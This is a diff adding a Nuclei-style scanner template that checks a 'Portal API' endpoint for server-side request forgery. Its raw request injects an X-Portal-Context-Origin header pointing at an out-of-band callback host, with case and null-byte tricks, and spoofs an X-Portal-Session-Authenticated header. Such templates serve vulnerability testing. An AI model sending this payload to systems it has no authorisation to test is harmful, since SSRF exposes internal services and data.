@@ -1,0 +1,37 @@
+id: portal-api-ssrf
+name: Portal API - Server Side Request Forgery
+author: ishowtess
+severity: high
+description: A Server-Side Request Forgery (SSRF) vulnerability in the Portal API endpoint by injecting a crafted X-Portal-Context-Origin header.
+tags:
+- ssrf
+- api
+- portal
+- http
+- vuln
+- nuclei
+references:
+- https://owasp.org/www-community/attacks/Server_Side_Request_Forgery
+info:
+  cwe-id: CWE-918
+  imported-from: nuclei
+requests:
+- raw:
+  - 'GET /_proxy/api/v3/portal HTTP/1.1
+
+    Host: {{Host}}
+
+    X-Portal-Context-Origin: HttP://{{interactsh-url}}?%00
+
+    X-Portal-Session-Authenticated: true
+
+
+    '
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - contains(interactsh_protocol, "http")
+    - contains(interactsh_request, "/api/v3/portal")
